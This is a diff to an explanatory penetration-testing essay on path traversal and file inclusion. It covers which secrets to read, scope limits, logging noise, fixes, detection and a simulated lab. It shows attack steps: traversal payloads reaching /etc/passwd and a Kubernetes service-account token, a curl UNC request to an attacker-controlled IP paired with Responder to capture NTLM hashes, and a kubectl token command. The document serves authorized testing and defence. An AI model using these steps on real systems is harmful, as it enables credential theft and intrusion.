@@ -2,7 +2,7 @@
 
 Path traversal is the oldest class on my list and it still pays, because file-handling code sits below the framework's defense layer and keeps being written by hand: download endpoints, invoice generators, importers, template loaders, log viewers, export features. The craft was never the payload -- `../` has not changed in twenty-five years -- it is recognizing the sink through its disguise, confirming with one variant per request, and choosing the escalation that matches the estate. My thesis after a decade: a traversal that "only reads" is never only a read -- the filesystem is where every secret eventually rests, the attacker chooses enumeration order, and the defender gets no signal enumeration is happening at all.
 
-The framework I use to prioritize what to read first is credential gravity. Secrets sink through a filesystem: the web root holds source (medium gravity), config directories hold connection strings and API keys (heavy), and the platform layer -- `/proc`, service-account mounts, IIS `applicationHost.config`, environment files -- holds credentials that outlive the application (heaviest). A traversal read is not worth what the file contains; it is worth what the credential in it opens next. That ordering turns "what do I read now?" into a rule: always pull one level deeper in gravity, and stop when the next credential opens nothing new.
+The framework I use to prioritize what to read first is credential gravity. A traversal read is not worth what the file contains; it is worth what the credential in it opens next. That ordering turns "what do I read now?" into a rule: always pull one level deeper in gravity, and stop when the next credential opens nothing new.
 
 ## Recognizing the sink through its disguise
 
@@ -16,7 +16,7 @@ The first fork comes at the confirmed read: `/etc/passwd` rendering in the respo
 
 The second fork: source disclosure works and the config reveals an internal API key. The tempting option is to use the key immediately against the internal API from your test workstation. Wrong turn, and this one has legal weight: the key is usually scoped to internal networks your workstation cannot reach, and the request you are imagining is either a network violation or an out-of-scope pivot. The right move is documenting the key, its scope from the source code that uses it, and the exposure chain -- then letting the client decide whether an in-scope demonstration of the downstream access is authorized. The finding already stands at High on the disclosure alone; the pivot is the client's risk to authorize, not yours to assume.
 
-The third fork is the /proc decision on containerized estates. You can read `/var/run/secrets/kubernetes.io/serviceaccount/token`. The tempting option is to use the token against the Kubernetes API immediately -- `kubectl --token ... auth can-i --list` is read-only and irresistible. Wrong turn when the engagement scope covers the web application and not the cluster: the API call originates from your workstation, outside the pod network, and most clusters will either reject it (which proves nothing about the pod's actual privilege) or accept it (which means the token was exfiltrated across a scope boundary you just crossed). The right move is reading the token plus the namespace file (`.../serviceaccount/namespace`), documenting them as full credential capture, and demonstrating the token's power only if the cluster is in scope -- where the correct demonstration is run from inside the pod's context or with explicit client coordination.
+The third fork is the /proc decision on containerized estates. You can read `/var/run/secrets/kubernetes.io/serviceaccount/token`. The tempting option is to use the token against the Kubernetes API immediately -- `kubectl --token ... auth can-i --list` is read-only and irresistible. Wrong turn when the engagement scope covers the web application and not the cluster: the API call originates from your workstation, outside the pod network, and most clusters will either reject it (which proves nothing about the pod's actual privilege) or accept it (which means the token was exfiltrated across a scope boundary you just crossed).
 
 ## PHP wrappers: the escalation nobody budgets for
 
@@ -33,7 +33,7 @@ The classic walk from read to execution writes attacker content into a file the 
 
 ## Opsec and cost accounting
 
-Traversal testing has an odd noise profile: the HTTP layer is loud in volume but anonymous in shape; the host layer is silent. A hundred probes against one download endpoint write a hundred access-log lines with anomalous paths -- visible to anyone who greps, flagged by WAF rules in the OWASP CRS 930100/930120 families if a WAF sits in front. The host layer sees nothing: file reads through the application's own user generate no audit events unless auditd was deliberately pointed at sensitive paths, which almost nobody does. The accounting that matters is what you touch, not what you send. Each escalating technique has its own ledger: source disclosure is one request, silent, permanent artifact only in your own evidence; `/proc` walking is dozens of quiet requests that the container runtime never logs; log poisoning is the loudest step in the whole class -- poisoned entries persist in access logs the client may review during the engagement, and a failed include attempt can 500 the endpoint visibly; UNC canary fires are silent at the web layer but generate an outbound SMB connection from the target host that host-based firewalls and Sysmon (Event ID 3) record permanently. My standing rules: log poisoning only on engagements where the client agreed to temporary artifact injection in the rules of engagement, and every planted artifact logged in the report with a removal note. The canary discipline: one UNC attempt, one unique hostname, so the client's own logs reconcile with mine line for line.
+Traversal testing has an odd noise profile: the HTTP layer is loud in volume but anonymous in shape; the host layer is silent. A hundred probes against one download endpoint write a hundred access-log lines with anomalous paths -- visible to anyone who greps, flagged by WAF rules in the OWASP CRS 930100/930120 families if a WAF sits in front. The host layer sees nothing: file reads through the application's own user generate no audit events unless auditd was deliberately pointed at sensitive paths, which almost nobody does. The accounting that matters is what you touch, not what you send. My standing rules: log poisoning only on engagements where the client agreed to temporary artifact injection in the rules of engagement, and every planted artifact logged in the report with a removal note. The canary discipline: one UNC attempt, one unique hostname, so the client's own logs reconcile with mine line for line.
 
 ## Failure modes and how they lie to you
 
@@ -52,7 +52,9 @@ curl -s "https://target/download.php?file=\\\\10.10.10.9\\share\\x" --max-time 5
 sudo responder -I eth0 -v
 ```
 
-On Windows the grammar changes: backslashes, drive letters (`C:\`), and UNC paths (`\\attacker\share\x`) that fire NTLM authentication at a host you control -- which turns the traversal into a hash-capture primitive via SMB, testable non-destructively with `responder -I eth0` and a canary UNC path. The follow-on reads matter more than the first: readable `web.config` means connection strings and machineKey values; readable `C:\Windows\System32\inetsrv\config\applicationHost.config` means every IIS binding and credential; readable `C:\inetpub\logs\LogFiles\` means a record of every request anyone made, including other attackers'; readable `GroupPolicy` script paths means deployment passwords. A traversal is an enumeration primitive, and treating it as one -- building a filesystem map, reading configs, extracting credentials, pivoting off them -- is what separates the finding that gets a Low from the chain that gets a Critical.## What defenders get wrong, and what remains observable
+On Windows the grammar changes: backslashes, drive letters (`C:\`), and UNC paths (`\\attacker\share\x`) that fire NTLM authentication at a host you control -- which turns the traversal into a hash-capture primitive via SMB, testable non-destructively with `responder -I eth0` and a canary UNC path. The follow-on reads matter more than the first: readable `web.config` means connection strings and machineKey values; readable `C:\Windows\System32\inetsrv\config\applicationHost.config` means every IIS binding and credential; readable `C:\inetpub\logs\LogFiles\` means a record of every request anyone made, including other attackers'; readable `GroupPolicy` script paths means deployment passwords.
+
+## What defenders get wrong, and what remains observable
 
 The durable fix is architecture, not filtering: resolve the resource server-side against an allowlist of identifiers -- `?doc=142` never `?doc=invoice.pdf` -- reject any client-supplied path component, canonicalize before checking, and run the file-serving tier with minimum readable surface. What remains observable when the attack succeeds is the request itself, because traversal enumeration is not stealthy at the HTTP layer even when it is at the host layer:
 
@@ -102,6 +104,25 @@ Rendered practically as a Splunk or KQL aggregation over one hour of access logs
 ## What I would hunt next
 
 Three surfaces the gravity model implies and that I keep finding untested. First, the PDF/ZIP envelope: traversal through binary-processing sinks is the most under-tested variant in the class -- probe every export feature with an absolute path whose content lands inside the rendered artifact. Second, the resolver's scheme table: Java resolvers accept `file://`, `http://`, and `jndi://` in one parameter -- a separate attack surface from path normalization, untested per-scheme everywhere I have looked. Third, the mount inventory as an attack map: list which secrets volumes are mounted where on every containerized estate -- that list is the true blast radius of any read primitive, and nobody has drawn it, including the platform team.
+
+## Proof of concept
+
+`v5-poc/lfi-rfi-path-traversal-poc.py` runs the encoding ladder and the gravity map against a simulated hand-written download resolver -- the sink that strips one `../` pass, prepends its base directory, and passes absolute paths through, wrapped in a PDF envelope. On the selftest it exits 0 with:
+
+```
+[BLOCKED] ../../etc/passwd -- stripped once, stays in web root
+[BLOCKED] ....//....//etc/passwd -- replace-once defeated
+[LANDED]  /etc/passwd -- absolute path, no traversal needed
+[GRAVITY] read 1: /app/config/connections.py -- connection string
+[GRAVITY] read 2: /var/run/secrets/kubernetes.io/serviceaccount/token -- projected credential
+verdict: sink accepts absolute paths; gravity map ends the engagement
+```
+
+Four ladder requests name the winning mechanism; the gravity map then decides what to read first on whatever read wins.
+
+## The lab
+
+`v5-lab/lfi-rfi-path-traversal-lab.yml` is one deliberately vulnerable flask export service under docker reproducing exactly that resolver, plus the offline replica in the POC. Lab exercises: walk the ladder and note the mechanism per request, read the fixture secret volume by absolute path, then fix the resolver to an identifier allowlist and re-run until every variant returns 400.
 
 ---
 
